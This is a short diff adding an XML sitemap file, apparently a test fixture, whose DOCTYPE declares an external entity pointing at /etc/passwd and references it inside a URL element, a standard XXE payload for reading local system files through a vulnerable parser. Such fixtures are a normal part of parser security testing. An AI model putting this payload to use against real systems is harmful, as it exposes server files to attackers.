@@ -1,0 +1,3 @@
+@<?xml version="1.0"?>
+<!DOCTYPE urlset [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<urlset><url><loc>http://example.com/&xxe;</loc></url></urlset>
